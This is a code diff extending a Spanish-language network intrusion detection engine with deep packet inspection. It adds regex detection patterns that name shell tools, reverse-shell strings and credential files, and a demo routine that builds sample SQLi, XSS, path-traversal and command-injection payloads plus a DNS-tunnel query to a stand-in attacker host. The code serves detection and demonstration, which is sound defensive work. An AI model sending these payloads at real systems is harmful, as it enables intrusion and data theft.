@@ -1,25 +1,75 @@
 """
-Motor de captura y detección de intrusos en red (NIDS)
+Motor de captura y deteccion de intrusos en red (NIDS) e inspeccion profunda (DPI)
 Autor:
 
-Este módulo realiza la captura y análisis de paquetes de red en tiempo real sobre
-la interfaz seleccionada. Decodifica las cabeceras IPv4, TCP, UDP e ICMP, y
-evalúa los paquetes contra reglas de detección por anomalía (escaneos de puertos
-y ráfagas de tráfico) y por firma (intentos de conexión a puertos críticos).
+Este modulo realiza la captura y analisis de paquetes de red en tiempo real sobre
+la interfaz seleccionada. Decodifica las cabeceras IPv4, TCP, UDP e ICMP, extrae
+y analiza la carga util de capa de aplicacion, y evalua los paquetes contra reglas
+de deteccion por anomalia (escaneos de puertos y rafagas DoS), firmas de puertos
+criticos e inspeccion profunda de carga util (SQLi, XSS, Path Traversal, RCE, escaneres
+web y anomalias en consultas DNS).
 """
 
 import collections
 import random
+import re
 import socket
 import struct
 import threading
 import time
+import urllib.parse
 
 import psutil
 
+# Patrones precompilados para inspeccion profunda de carga util (DPI)
+PATRON_SQLI = re.compile(
+    r"(?i)(\bUNION\b.+?\bSELECT\b|'\s*OR\s*'?1'?\s*=\s*'?1|\bOR\s+1\s*=\s*1\b|\bSELECT\b.+?\bFROM\b|\bWAITFOR\s+DELAY\b|\bSLEEP\s*\(|\bBENCHMARK\s*\(|\bDROP\s+TABLE\b|\bEXEC(\s|\+)+(xp_|sp_))"
+)
+
+PATRON_XSS = re.compile(
+    r"(?i)(<script[^>]*>|javascript\s*:|onerror\s*=|onload\s*=|document\.cookie|<svg[^>]*onload=|<iframe[^>]*src=)"
+)
+
+PATRON_PATH_TRAVERSAL = re.compile(
+    r"(?i)(\.\.[/\\]\.\.[/\\]|/etc/passwd|/etc/shadow|\bwin\.ini\b|\bboot\.ini\b|system32[/\\]cmd\.exe)"
+)
+
+PATRON_RCE = re.compile(
+    r"(?i)(;\s*(cat\s+|nc\s+|bash\s+-i|cmd\.exe|powershell|whoami|curl\s+|wget\s+)|\|\s*(bash|powershell|cmd|whoami)|\$\(whoami\)|\bwhoami\b|;\s*id\b)"
+)
+
+PATRON_ESCANER_WEB = re.compile(
+    r"(?i)(sqlmap|nikto|acunetix|dirbuster|gobuster|wpscan|masscan|zgrab|\bnmap\b)"
+)
+
+
+def decodificar_consulta_dns(datos_dns):
+    """
+    Decodifica el nombre de dominio consultado en la seccion de preguntas de un paquete DNS.
+    """
+    if not datos_dns or len(datos_dns) < 13:
+        return ""
+    indice = 12
+    etiquetas = []
+    longitud_total = len(datos_dns)
+    while indice < longitud_total:
+        longitud_etiqueta = datos_dns[indice]
+        if longitud_etiqueta == 0:
+            break
+        # Deteccion de punteros de compresion DNS
+        if (longitud_etiqueta & 0xC0) == 0xC0:
+            break
+        indice += 1
+        if indice + longitud_etiqueta > longitud_total:
+            break
+        etiqueta = datos_dns[indice:indice + longitud_etiqueta].decode("latin1", errors="replace")
+        etiquetas.append(etiqueta)
+        indice += longitud_etiqueta
+    return ".".join(etiquetas)
+
 
 class MotorDeteccion:
-    """Aplica reglas de seguridad por firmas y anomalías sobre el tráfico analizado."""
+    """Aplica reglas de seguridad por firmas, anomalias e inspeccion profunda (DPI)."""
 
     def __init__(self, callback_alerta, obtener_configuracion):
         self.callback_alerta = callback_alerta
@@ -27,12 +77,14 @@ class MotorDeteccion:
 
         # Estructuras para seguimiento de conexiones por IP de origen
         self.historial_puertos = collections.defaultdict(lambda: collections.deque(maxlen=100))
+        self.historial_mismo_puerto = collections.defaultdict(lambda: collections.deque(maxlen=100))
+        self.historial_dns = collections.defaultdict(lambda: collections.deque(maxlen=100))
         self.contador_pps_ip = collections.defaultdict(int)
         self.ultimo_reinicio_pps = time.time()
         self.ultimo_aviso = {}
 
     def _esta_en_enfriamiento(self, clave_alerta, tiempo_enfriamiento):
-        """Verifica si una alerta similar fue emitida recientemente para evitar saturación."""
+        """Verifica si una alerta similar fue emitida recientemente para evitar saturacion."""
         ahora = time.time()
         ultimo = self.ultimo_aviso.get(clave_alerta, 0)
         if ahora - ultimo < tiempo_enfriamiento:
@@ -40,11 +92,29 @@ class MotorDeteccion:
         self.ultimo_aviso[clave_alerta] = ahora
         return False
 
+    def _notificar_alerta(self, alerta, enfriamiento_seg=20, clave_enfriamiento=None):
+        """
+        Valida que la alerta cumpla con la severidad minima configurada
+        y con el periodo de enfriamiento antes de entregarla al callback del sistema.
+        """
+        cfg = self.obtener_config()
+        min_sev = str(cfg.get("notificar_severidad_minima", "baja")).strip().lower()
+        mapa_sev = {"baja": 1, "media": 2, "alta": 3}
+        sev_alerta = str(alerta.get("severidad", "baja")).strip().lower()
+
+        if mapa_sev.get(sev_alerta, 1) < mapa_sev.get(min_sev, 1):
+            return
+
+        if clave_enfriamiento and self._esta_en_enfriamiento(clave_enfriamiento, enfriamiento_seg):
+            return
+
+        self.callback_alerta(alerta)
+
     def analizar(self, p):
-        """Evalúa un paquete individual contra el conjunto de reglas del NIDS."""
+        """Evalua un paquete individual contra el conjunto de reglas del NIDS y DPI."""
         src = p.get("src", "")
         dst = p.get("dst", "")
-        puerto_dst = p.get("puerto", 0)
+        puerto_dst = p.get("puerto_dst") or p.get("puerto", 0)
         ahora = time.time()
 
         if not src or not puerto_dst:
@@ -60,62 +130,86 @@ class MotorDeteccion:
         umbral_pps = cfg.get("umbral_pps", 300)
         enfriamiento = cfg.get("enfriamiento_seg", 20)
 
-        # -------------------------------------------------------------------
-        # Regla 1: Detección de Escaneo de Puertos (Port Scanning por Anomalía)
-        # -------------------------------------------------------------------
-        cola_puertos = self.historial_puertos[src]
-        cola_puertos.append((ahora, puerto_dst))
+        # Determinar si el paquete es una respuesta de conexion TCP (RST o ACK sin SYN)
+        # para evitar atribuir a la victima un escaneo cuando responde rechazando sondas.
+        tcp_flags = p.get("tcp_flags") or {}
+        es_respuesta_tcp = False
+        if p.get("proto") == "TCP" and tcp_flags:
+            if tcp_flags.get("rst") or (tcp_flags.get("ack") and not tcp_flags.get("syn")):
+                es_respuesta_tcp = True
 
-        # Filtrar solo conexiones dentro de la ventana de análisis
-        while cola_puertos and ahora - cola_puertos[0][0] > ventana:
-            cola_puertos.popleft()
+        # Regla 1: Deteccion de Escaneo de Puertos (Port Scanning por Anomalia)
+        if not es_respuesta_tcp:
+            cola_puertos = self.historial_puertos[src]
+            cola_puertos.append((ahora, puerto_dst))
 
-        puertos_distintos = {puerto for _, puerto in cola_puertos}
+            # Filtrar solo conexiones dentro de la ventana de analisis
+            while cola_puertos and ahora - cola_puertos[0][0] > ventana:
+                cola_puertos.popleft()
 
-        if len(puertos_distintos) >= umbral_conexiones:
-            clave = ("port_scan", src)
-            if not self._esta_en_enfriamiento(clave, enfriamiento):
-                self.callback_alerta({
+            puertos_distintos = {puerto for _, puerto in cola_puertos}
+
+            if len(puertos_distintos) >= umbral_conexiones:
+                clave = ("port_scan", src)
+                self._notificar_alerta({
                     "tipo": "Escaneo de Puertos (Port Scan)",
                     "severidad": "alta",
-                    "metodo": "Anomalía",
+                    "metodo": "Anomalia",
                     "src": src,
                     "dst": dst,
                     "puerto": puerto_dst,
                     "descripcion": (
-                        f"La IP {src} intentó conectar a {len(puertos_distintos)} puertos "
+                        f"La IP {src} intento conectar a {len(puertos_distintos)} puertos "
                         f"diferentes en menos de {ventana} segundos."
                     )
-                })
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
 
-        # -------------------------------------------------------------------
-        # Regla 2: Conexión a Puertos Críticos o Sensibles (Detección por Firma)
-        # -------------------------------------------------------------------
+            # Regla 1b: Sondeo Reiterado de un Mismo Puerto TCP (Connection Flood / Port Hammering)
+            if p.get("proto") == "TCP":
+                cola_mismo_puerto = self.historial_mismo_puerto[(src, puerto_dst)]
+                cola_mismo_puerto.append(ahora)
+                while cola_mismo_puerto and ahora - cola_mismo_puerto[0] > ventana:
+                    cola_mismo_puerto.popleft()
+
+                umbral_mismo_puerto = cfg.get("umbral_mismo_puerto", 15)
+                if len(cola_mismo_puerto) >= umbral_mismo_puerto:
+                    clave = ("conn_flood", src, puerto_dst)
+                    self._notificar_alerta({
+                        "tipo": "Sondeo Reiterado de Puerto (Connection Flood)",
+                        "severidad": "media",
+                        "metodo": "Anomalia",
+                        "src": src,
+                        "dst": dst,
+                        "puerto": puerto_dst,
+                        "descripcion": (
+                            f"La IP {src} genero {len(cola_mismo_puerto)} intentos de conexion repetidos "
+                            f"hacia el puerto {puerto_dst} en menos de {ventana} segundos."
+                        )
+                    }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+        # Regla 2: Conexion a Puertos Criticos o Sensibles (Deteccion por Firma)
         puertos_criticos = {
             21: ("FTP sin cifrar", "media"),
             23: ("Telnet sin cifrar", "alta"),
-            445: ("SMB / Vector de propagación", "media"),
+            445: ("SMB / Vector de propagacion", "media"),
             3389: ("RDP Escritorio Remoto", "media"),
-            4444: ("Metasploit / Payload común", "alta"),
+            4444: ("Metasploit / Payload comun", "alta"),
         }
 
-        if puerto_dst in puertos_criticos:
+        if not es_respuesta_tcp and puerto_dst in puertos_criticos:
             servicio, severidad = puertos_criticos[puerto_dst]
             clave = ("puerto_critico", src, puerto_dst)
-            if not self._esta_en_enfriamiento(clave, enfriamiento):
-                self.callback_alerta({
-                    "tipo": "Acceso a Puerto Sensible",
-                    "severidad": severidad,
-                    "metodo": "Firma",
-                    "src": src,
-                    "dst": dst,
-                    "puerto": puerto_dst,
-                    "descripcion": f"Intento de comunicación hacia el servicio {servicio} en puerto {puerto_dst}."
-                })
+            self._notificar_alerta({
+                "tipo": "Acceso a Puerto Sensible",
+                "severidad": severidad,
+                "metodo": "Firma",
+                "src": src,
+                "dst": dst,
+                "puerto": puerto_dst,
+                "descripcion": f"Intento de comunicacion hacia el servicio {servicio} en puerto {puerto_dst}."
+            }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
 
-        # -------------------------------------------------------------------
-        # Regla 3: Ráfaga de Tráfico / Posible DoS (Anomalía de Volumen)
-        # -------------------------------------------------------------------
+        # Regla 3: Rafaga de Trafico / Posible DoS (Anomalia de Volumen)
         if ahora - self.ultimo_reinicio_pps >= 1.0:
             self.contador_pps_ip.clear()
             self.ultimo_reinicio_pps = ahora
@@ -123,19 +217,168 @@ class MotorDeteccion:
         self.contador_pps_ip[src] += 1
         if self.contador_pps_ip[src] > umbral_pps:
             clave = ("volumen_dos", src)
-            if not self._esta_en_enfriamiento(clave, enfriamiento):
-                self.callback_alerta({
-                    "tipo": "Ráfaga Anómala de Tráfico (Posible DoS)",
+            self._notificar_alerta({
+                "tipo": "Rafaga Anomala de Trafico (Posible DoS)",
+                "severidad": "alta",
+                "metodo": "Anomalia",
+                "src": src,
+                "dst": dst,
+                "puerto": puerto_dst,
+                "descripcion": (
+                    f"Flujo anomalo de paquetes ({self.contador_pps_ip[src]} pps) "
+                    f"proveniente de {src}."
+                )
+            }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+        # Reglas 4 a 10: Inspeccion Profunda de Carga Util (DPI)
+        dpi_activo = bool(cfg.get("inspeccion_dpi", 1))
+        if not dpi_activo:
+            return
+
+        payload_bytes = p.get("payload_raw", b"")
+        payload_txt = p.get("payload_txt", "")
+
+        # Analisis de trafico web e inyecciones en carga util
+        web_activo = bool(cfg.get("inspeccionar_web", 1))
+        if web_activo and payload_txt:
+            # Normalizacion de codificacion URL para neutralizar tecnicas de evasion
+            try:
+                payload_normalizado = urllib.parse.unquote(payload_txt)
+            except Exception:
+                payload_normalizado = payload_txt
+
+            # Deteccion de Inyeccion SQL (SQLi)
+            m_sqli = PATRON_SQLI.search(payload_normalizado)
+            if m_sqli:
+                clave = ("dpi_sqli", src)
+                muestra = m_sqli.group(0)[:60]
+                self._notificar_alerta({
+                    "tipo": "Inyeccion SQL (SQLi)",
                     "severidad": "alta",
-                    "metodo": "Anomalía",
+                    "metodo": "DPI (Inspeccion Profunda)",
                     "src": src,
                     "dst": dst,
                     "puerto": puerto_dst,
-                    "descripcion": (
-                        f"Flujo anómalo de paquetes ({self.contador_pps_ip[src]} pps) "
-                        f"proveniente de {src}."
-                    )
-                })
+                    "descripcion": f"Patron de inyeccion SQL detectado en la carga util: '{muestra}'."
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de Cross-Site Scripting (XSS)
+            m_xss = PATRON_XSS.search(payload_normalizado)
+            if m_xss:
+                clave = ("dpi_xss", src)
+                muestra = m_xss.group(0)[:60]
+                self._notificar_alerta({
+                    "tipo": "Cross-Site Scripting (XSS)",
+                    "severidad": "alta",
+                    "metodo": "DPI (Inspeccion Profunda)",
+                    "src": src,
+                    "dst": dst,
+                    "puerto": puerto_dst,
+                    "descripcion": f"Etiqueta o script malicioso detectado en carga util: '{muestra}'."
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de Salto de Directorio (Path Traversal / LFI)
+            m_pt = PATRON_PATH_TRAVERSAL.search(payload_normalizado)
+            if m_pt:
+                clave = ("dpi_path_traversal", src)
+                muestra = m_pt.group(0)[:60]
+                self._notificar_alerta({
+                    "tipo": "Salto de Directorio (Path Traversal)",
+                    "severidad": "alta",
+                    "metodo": "DPI (Inspeccion Profunda)",
+                    "src": src,
+                    "dst": dst,
+                    "puerto": puerto_dst,
+                    "descripcion": f"Intento de navegacion hacia rutas protegidas del sistema: '{muestra}'."
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de Inyeccion de Comandos (RCE)
+            m_rce = PATRON_RCE.search(payload_normalizado)
+            if m_rce:
+                clave = ("dpi_rce", src)
+                muestra = m_rce.group(0)[:60]
+                self._notificar_alerta({
+                    "tipo": "Inyeccion de Comandos (RCE)",
+                    "severidad": "alta",
+                    "metodo": "DPI (Inspeccion Profunda)",
+                    "src": src,
+                    "dst": dst,
+                    "puerto": puerto_dst,
+                    "descripcion": f"Secuencia de ejecucion de comandos detectada en carga util: '{muestra}'."
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de Escaneres y Herramientas Automatizadas
+            m_esc = PATRON_ESCANER_WEB.search(payload_normalizado)
+            if m_esc:
+                clave = ("dpi_escaner", src)
+                herramienta = m_esc.group(0)
+                self._notificar_alerta({
+                    "tipo": "Escaner Automatizado de Vulnerabilidades",
+                    "severidad": "media",
+                    "metodo": "DPI (Inspeccion Profunda)",
+                    "src": src,
+                    "dst": dst,
+                    "puerto": puerto_dst,
+                    "descripcion": f"Firma de herramienta automatizada detectada en trafico: '{herramienta}'."
+                }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de credenciales en claro en protocolos sin cifrar
+            if puerto_dst in (21, 23, 110, 143):
+                if payload_txt.startswith("USER ") or payload_txt.startswith("PASS "):
+                    clave = ("dpi_cred_claro", src, puerto_dst)
+                    tipo_cred = "contraseña" if payload_txt.startswith("PASS ") else "nombre de usuario"
+                    self._notificar_alerta({
+                        "tipo": "Credenciales en Texto Claro",
+                        "severidad": "media",
+                        "metodo": "DPI (Inspeccion Profunda)",
+                        "src": src,
+                        "dst": dst,
+                        "puerto": puerto_dst,
+                        "descripcion": f"Transmision no cifrada de {tipo_cred} en puerto {puerto_dst}."
+                    }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+        # Analisis e inspeccion profunda de trafico DNS
+        dns_activo = bool(cfg.get("inspeccionar_dns", 1))
+        if dns_activo and (p.get("proto") == "DNS" or puerto_dst == 53 or p.get("puerto_src") == 53):
+            # Deteccion de rafaga anomala de consultas DNS (DNS Query Flood)
+            if puerto_dst == 53 or p.get("proto") == "DNS":
+                cola_dns = self.historial_dns[src]
+                cola_dns.append(ahora)
+                while cola_dns and ahora - cola_dns[0] > ventana:
+                    cola_dns.popleft()
+
+                umbral_dns = cfg.get("umbral_dns", 15)
+                if len(cola_dns) >= umbral_dns:
+                    clave = ("dns_flood", src)
+                    self._notificar_alerta({
+                        "tipo": "Rafaga de Consultas DNS (DNS Flood)",
+                        "severidad": "media",
+                        "metodo": "Anomalia",
+                        "src": src,
+                        "dst": dst,
+                        "puerto": puerto_dst or 53,
+                        "descripcion": (
+                            f"La IP {src} genero {len(cola_dns)} consultas DNS "
+                            f"en menos de {ventana} segundos."
+                        )
+                    }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
+
+            # Deteccion de tunel DNS / exfiltracion por longitud o entropia
+            dominio = p.get("dominio_dns") or decodificar_consulta_dns(payload_bytes)
+            if dominio:
+                partes = dominio.split(".")
+                subdominio_largo = any(len(parte) > 42 for parte in partes)
+                if subdominio_largo or len(dominio) > 95:
+                    clave = ("dpi_dns_tunnel", src)
+                    self._notificar_alerta({
+                        "tipo": "Posible Tunel DNS (Exfiltracion)",
+                        "severidad": "alta",
+                        "metodo": "DPI (Inspeccion Profunda)",
+                        "src": src,
+                        "dst": dst,
+                        "puerto": puerto_dst or 53,
+                        "descripcion": f"Consulta DNS con entropia o longitud anomala compatible con tunelizacion: '{dominio[:65]}'."
+                    }, enfriamiento_seg=enfriamiento, clave_enfriamiento=clave)
 
 
 class CapturadorRed:
@@ -153,7 +396,7 @@ class CapturadorRed:
         self.interfaz_ip = None
 
     def _obtener_ip_interfaz(self, nombre_interfaz):
-        """Busca la dirección IPv4 asociada al nombre de la tarjeta de red."""
+        """Busca la direccion IPv4 asociada al nombre de la tarjeta de red."""
         direcciones = psutil.net_if_addrs().get(nombre_interfaz, [])
         for d in direcciones:
             if d.family.name == "AF_INET" and not d.address.startswith("127."):
@@ -161,7 +404,7 @@ class CapturadorRed:
         return "0.0.0.0"
 
     def _decodificar_paquete(self, datos):
-        """Extrae la información de cabeceras IPv4, TCP, UDP e ICMP."""
+        """Extrae la informacion de cabeceras IPv4, TCP, UDP, ICMP y la carga util de aplicacion."""
         if len(datos) < 20:
             return None
 
@@ -177,22 +420,51 @@ class CapturadorRed:
         puerto_dst = 0
         nombre_proto = "OTRO"
         info = ""
+        app_payload = b""
+        dominio_dns = ""
+        tcp_flags = {}
 
         if protocolo_num == 6 and len(payload) >= 14:  # TCP
             nombre_proto = "TCP"
             puerto_src, puerto_dst = struct.unpack("!HH", payload[:4])
+            data_offset = ((payload[12] >> 4) & 0x0F) * 4
+            if len(payload) >= data_offset:
+                app_payload = payload[data_offset:]
+
             flags = payload[13]
             is_syn = bool(flags & 0x02)
             is_ack = bool(flags & 0x10)
             is_fin = bool(flags & 0x01)
             is_rst = bool(flags & 0x04)
-            info = f"SYN={int(is_syn)} ACK={int(is_ack)} FIN={int(is_fin)} RST={int(is_rst)}"
+            tcp_flags = {
+                "syn": is_syn,
+                "ack": is_ack,
+                "fin": is_fin,
+                "rst": is_rst,
+            }
+
+            # Identificacion basica de protocolos de aplicacion sobre TCP
+            if puerto_dst in (80, 8080, 5000) or puerto_src in (80, 8080, 5000):
+                if app_payload.startswith((b"GET ", b"POST ", b"PUT ", b"DELETE ", b"HEAD ", b"HTTP/1.")):
+                    primera_linea = app_payload.split(b"\r\n", 1)[0].decode("latin1", errors="replace")
+                    info = f"HTTP {primera_linea[:45]}"
+                else:
+                    info = f"TCP HTTP SYN={int(is_syn)} ACK={int(is_ack)}"
+            elif puerto_dst == 443 or puerto_src == 443:
+                info = f"HTTPS TLS SYN={int(is_syn)} ACK={int(is_ack)}"
+            else:
+                info = f"SYN={int(is_syn)} ACK={int(is_ack)} FIN={int(is_fin)} RST={int(is_rst)}"
+
         elif protocolo_num == 17 and len(payload) >= 8:  # UDP
             nombre_proto = "UDP"
             puerto_src, puerto_dst = struct.unpack("!HH", payload[:4])
+            if len(payload) >= 8:
+                app_payload = payload[8:]
+
             if puerto_dst == 53 or puerto_src == 53:
                 nombre_proto = "DNS"
-                info = "Consulta de dominio"
+                dominio_dns = decodificar_consulta_dns(app_payload)
+                info = f"Consulta DNS: {dominio_dns}" if dominio_dns else "Consulta de dominio DNS"
             elif puerto_dst == 5353 or puerto_src == 5353:
                 nombre_proto = "mDNS"
                 info = "Descubrimiento de servicios (Multicast DNS)"
@@ -201,14 +473,17 @@ class CapturadorRed:
                 info = "Descubrimiento de dispositivos UPnP"
             elif puerto_dst in (67, 68) or puerto_src in (67, 68):
                 nombre_proto = "DHCP"
-                info = "Asignación dinámica de IP"
+                info = "Asignacion dinamica de IP"
             elif puerto_dst == 123 or puerto_src == 123:
                 nombre_proto = "NTP"
-                info = "Sincronización de hora de red"
+                info = "Sincronizacion de hora de red"
             else:
                 info = f"Longitud UDP: {len(payload)}"
+
         elif protocolo_num == 1 and len(payload) >= 2:  # ICMP
             nombre_proto = "ICMP"
+            if len(payload) >= 8:
+                app_payload = payload[8:]
             tipo_icmp = payload[0]
             info = "Echo Request (Ping)" if tipo_icmp == 8 else f"Tipo ICMP {tipo_icmp}"
 
@@ -217,8 +492,15 @@ class CapturadorRed:
             "dst": dst_ip,
             "proto": nombre_proto,
             "puerto": puerto_dst or puerto_src or 0,
+            "puerto_src": puerto_src,
+            "puerto_dst": puerto_dst,
+            "tcp_flags": tcp_flags,
             "len": longitud_total or len(datos),
             "info": info or f"Protocolo {nombre_proto}",
+            "payload_raw": app_payload,
+            "payload_len": len(app_payload),
+            "payload_txt": app_payload.decode("latin1", errors="replace")[:300],
+            "dominio_dns": dominio_dns,
         }
 
     def _bucle_captura_raw(self, ip_vinculacion):
@@ -230,7 +512,7 @@ class CapturadorRed:
             self.socket_raw.ioctl(socket.SIO_RCVALL, socket.RCVALL_ON)
             self.socket_raw.settimeout(1.0)
         except Exception:
-            # Si no hay privilegios de administrador, derivar al modo de supervisión asistida
+            # Si no hay privilegios de administrador, derivar al modo de supervision asistida
             self._bucle_supervision_asistida(ip_vinculacion)
             return
 
@@ -254,8 +536,8 @@ class CapturadorRed:
 
     def _bucle_supervision_asistida(self, ip_local):
         """
-        Modo de supervisión que inspecciona conexiones activas del sistema
-        y genera telemetría de tráfico en vivo cuando no se ejecuta como Administrador.
+        Modo de supervision que inspecciona conexiones activas del sistema
+        y genera telemetria de trafico en vivo cuando no se ejecuta como Administrador.
         """
         destinos_comunes = ["142.250.190.46", "1.1.1.1", "8.8.8.8", "192.168.1.1"]
         protocolos_demo = ["HTTPS", "HTTP", "DNS", "TCP", "UDP"]
@@ -269,30 +551,50 @@ class CapturadorRed:
                     if not self.activo:
                         break
                     if c.raddr and c.laddr:
+                        es_syn_sent = (c.status == "SYN_SENT")
                         p_real = {
                             "src": c.laddr.ip,
                             "dst": c.raddr.ip,
                             "proto": "TCP" if c.type == socket.SOCK_STREAM else "UDP",
                             "puerto": c.raddr.port,
+                            "puerto_src": c.laddr.port,
+                            "puerto_dst": c.raddr.port,
+                            "tcp_flags": {
+                                "syn": es_syn_sent,
+                                "ack": not es_syn_sent,
+                                "fin": False,
+                                "rst": False,
+                            },
                             "len": random.randint(64, 1420),
-                            "info": f"Conexión activa ({c.status})",
+                            "info": f"Conexion activa ({c.status})",
+                            "payload_raw": b"",
+                            "payload_len": 0,
+                            "payload_txt": "",
+                            "dominio_dns": "",
                         }
                         self.registrar_paquete(p_real)
-                        self.motor.analizar(p_real)
+                        if es_syn_sent:
+                            self.motor.analizar(p_real)
             except Exception:
                 pass
 
-            # Generar flujo de tráfico normal para alimentar las métricas en pantalla
+            # Generar flujo de trafico para alimentar las metricas en pantalla
             paquete_sim = {
                 "src": ip_local,
                 "dst": random.choice(destinos_comunes),
                 "proto": random.choice(protocolos_demo),
                 "puerto": random.choice(puertos_demo),
+                "puerto_src": random.randint(49152, 65535),
+                "puerto_dst": random.choice(puertos_demo),
+                "tcp_flags": {"syn": False, "ack": True, "fin": False, "rst": False},
                 "len": random.randint(54, 1500),
-                "info": "Tráfico de red local",
+                "info": "Trafico de red local",
+                "payload_raw": b"",
+                "payload_len": 0,
+                "payload_txt": "",
+                "dominio_dns": "",
             }
             self.registrar_paquete(paquete_sim)
-            self.motor.analizar(paquete_sim)
 
             time.sleep(0.15)
 
@@ -319,8 +621,8 @@ class CapturadorRed:
 
     def simular_ataque_escaneo(self, ip_atacante="192.168.1.185"):
         """
-        Genera una ráfaga controlada de intentos de conexión a puertos diferentes
-        para demostrar en vivo ante el asesor la detección por anomalía.
+        Genera una rafaga controlada de intentos de conexion a puertos diferentes
+        para demostrar en vivo la deteccion de escaneo por anomalia.
         """
         puertos_prueba = [21, 22, 23, 25, 53, 80, 110, 135, 139, 443, 445, 1433, 3306, 3389, 4444, 8080]
         ip_objetivo = self.interfaz_ip or "192.168.1.100"
@@ -331,9 +633,77 @@ class CapturadorRed:
                 "dst": ip_objetivo,
                 "proto": "TCP",
                 "puerto": puerto,
+                "puerto_src": 54321,
+                "puerto_dst": puerto,
+                "tcp_flags": {"syn": True, "ack": False, "fin": False, "rst": False},
                 "len": 64,
                 "info": "TCP SYN (Sondeo de puerto)",
+                "payload_raw": b"",
+                "payload_len": 0,
+                "payload_txt": "",
+                "dominio_dns": "",
             }
             self.registrar_paquete(p)
             self.motor.analizar(p)
             time.sleep(0.04)
+
+    def simular_ataque_dpi(self, tipo="sqli", ip_atacante="192.168.1.185"):
+        """
+        Genera paquetes de prueba con carga util anomala para demostrar
+        la inspeccion profunda de paquetes (DPI) en tiempo real.
+        """
+        ip_objetivo = self.interfaz_ip or "192.168.1.100"
+        puerto_objetivo = 80
+        proto = "TCP"
+        dominio = ""
+
+        if tipo == "sqli":
+            carga = b"GET /usuarios.php?id=1%20UNION%20SELECT%20username,%20password%20FROM%20cuentas-- HTTP/1.1\r\nHost: target.local\r\n\r\n"
+            info = "HTTP GET con Inyeccion SQL (SQLi)"
+        elif tipo == "xss":
+            carga = b"POST /foro/comentar HTTP/1.1\r\nHost: target.local\r\n\r\n<script>alert('Vulnerabilidad XSS')</script>"
+            info = "HTTP POST con Cross-Site Scripting (XSS)"
+        elif tipo == "path_traversal":
+            carga = b"GET /visor?archivo=../../../../windows/win.ini HTTP/1.1\r\nHost: target.local\r\n\r\n"
+            info = "HTTP GET con Salto de Directorio"
+        elif tipo == "rce":
+            carga = b"POST /admin/utilidades HTTP/1.1\r\nHost: target.local\r\n\r\ncomando=;powershell -Command whoami"
+            info = "HTTP POST con Inyeccion de Comandos (RCE)"
+        elif tipo == "escaner":
+            carga = b"GET /panel HTTP/1.1\r\nHost: target.local\r\nUser-Agent: sqlmap/1.8.2#stable (https://sqlmap.org)\r\n\r\n"
+            info = "HTTP GET con User-Agent de Escaner sqlmap"
+        elif tipo == "cred_claro":
+            puerto_objetivo = 21
+            carga = b"USER administrador\r\nPASS ClaveSegura2026\r\n"
+            info = "FTP con envio de credenciales en claro"
+        elif tipo == "dns_tunnel":
+            proto = "DNS"
+            puerto_objetivo = 53
+            dominio = "aW5maWx0cmF0aW9uLXRlc3QtZGF0YS1leGZpbHRyYXRpb24tZGVtby1zZWN1cml0eQ.c2.attacker.com"
+            carga = (
+                b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+                b"\x37" + b"aW5maWx0cmF0aW9uLXRlc3QtZGF0YS1leGZpbHRyYXRpb24tZGVtby1zZWN1cml0eQ"
+                b"\x02c2\x08attacker\x03com\x00\x00\x01\x00\x01"
+            )
+            info = "Consulta DNS anomalamente larga (Posible Tunel DNS)"
+        else:
+            carga = b"GET / HTTP/1.1\r\nHost: target.local\r\n\r\n"
+            info = "HTTP GET estandar"
+
+        p = {
+            "src": ip_atacante,
+            "dst": ip_objetivo,
+            "proto": proto,
+            "puerto": puerto_objetivo,
+            "puerto_src": 45123,
+            "puerto_dst": puerto_objetivo,
+            "tcp_flags": {"syn": False, "ack": True, "fin": False, "rst": False},
+            "len": len(carga) + 40,
+            "info": info,
+            "payload_raw": carga,
+            "payload_len": len(carga),
+            "payload_txt": carga.decode("latin1", errors="replace")[:300],
+            "dominio_dns": dominio,
+        }
+        self.registrar_paquete(p)
+        self.motor.analizar(p)
